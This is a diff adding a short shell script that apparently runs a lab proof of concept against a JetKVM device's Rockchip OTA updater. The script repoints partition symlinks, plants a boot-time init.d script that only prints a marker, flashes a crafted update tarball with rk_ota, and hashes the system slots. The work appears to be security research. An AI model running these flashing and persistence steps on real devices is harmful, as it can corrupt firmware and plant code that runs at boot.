@@ -1,0 +1,17 @@
+stty -echo; export PS1=''
+echo __BEGIN_identity_txt__; cat /version; uname -a; id; cat /proc/1/comm; echo __END_identity_txt__
+echo __BEGIN_vendor_app_txt__; ls -l /userdata/jetkvm/bin/ 2>&1; ls -l /usr/bin/rk_ota; cat /tmp/poc_marker 2>&1; echo __END_vendor_app_txt__
+echo __BEGIN_labdev_txt__; ls -l /dev/vd*; ls -l /dev/mmcblk0p8 /dev/mmcblk0p10; echo __END_labdev_txt__
+echo __BEGIN_byname_before_txt__; ls -l /dev/block/by-name/; echo __END_byname_before_txt__
+echo __BEGIN_labmap_txt__; for d in /sys/block/vd*; do echo "$d $(cat $d/serial)"; done; echo __END_labmap_txt__
+ln -sf /dev/vdc /dev/block/by-name/system_a; ln -sf /dev/vdb /dev/block/by-name/system_b; ln -sf /dev/vda /dev/block/by-name/misc
+echo __BEGIN_byname_txt__; ls -l /dev/block/by-name/system_a /dev/block/by-name/system_b /dev/block/by-name/misc; echo __END_byname_txt__
+echo __BEGIN_misc_before_txt__; rk_ota --misc=display; echo "rk_ota rc=$?"; echo __END_misc_before_txt__
+echo __BEGIN_poc_input_txt__; ls -l /root/poc/; ls -ld /mnt/sdcard/rk_update 2>&1; echo __END_poc_input_txt__
+mkdir -p /userdata/init.d; printf '#!/bin/sh\necho [PoC-B04-27-ud] /userdata/init.d/S01poc executed as uid='$(id -u)'\n' > /userdata/init.d/S01poc
+echo __BEGIN_userdata_poc_txt__; chmod 755 /userdata/init.d/S01poc; ls -l /userdata/init.d/; cat /proc/mounts | grep ' /userdata '; echo __END_userdata_poc_txt__
+echo __BEGIN_flash_txt__; rk_ota --misc=update --tar_path=/root/poc/update_ota_poc.tar --partition=system; echo "rk_ota rc=$?"; echo __END_flash_txt__
+echo __BEGIN_unpacked_txt__; ls -l /mnt/sdcard/rk_update/ 2>&1; echo __END_unpacked_txt__
+echo __BEGIN_misc_after_txt__; rk_ota --misc=display; echo "rk_ota rc=$?"; echo __END_misc_after_txt__
+echo __BEGIN_slot_md5_txt__; head -c 49713152 /dev/block/by-name/system_a | md5sum; head -c 49713152 /dev/block/by-name/system_b | md5sum; echo __END_slot_md5_txt__
+sync; poweroff -f
